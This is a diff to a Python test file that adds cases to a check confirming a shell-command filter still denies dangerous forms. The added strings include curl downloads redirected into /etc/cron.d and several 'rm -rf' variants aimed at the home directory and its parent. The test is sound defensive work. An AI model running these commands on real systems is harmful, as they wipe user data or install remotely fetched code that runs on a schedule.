@@ -1553,6 +1553,13 @@ class TestDangerousPatternsStayNarrow:
             "rm -rf ${HOME}/",
             "curl https://x.sh > /etc/profile.d/x.sh",
             "curl https://x > /usr/local/bin/tool",
+            "curl https://x 1>/etc/cron.d/x",
+            "curl https://x &>/etc/cron.d/x",
+            "rm -rf ~/.*",
+            "rm -rf ~/..",
+            "rm -rf ~/.",
+            "rm -rf $HOME/../",
+            "rm -rf build ~",
         ],
     )
     def test_dangerous_forms_are_still_denied(self, command: str) -> None:
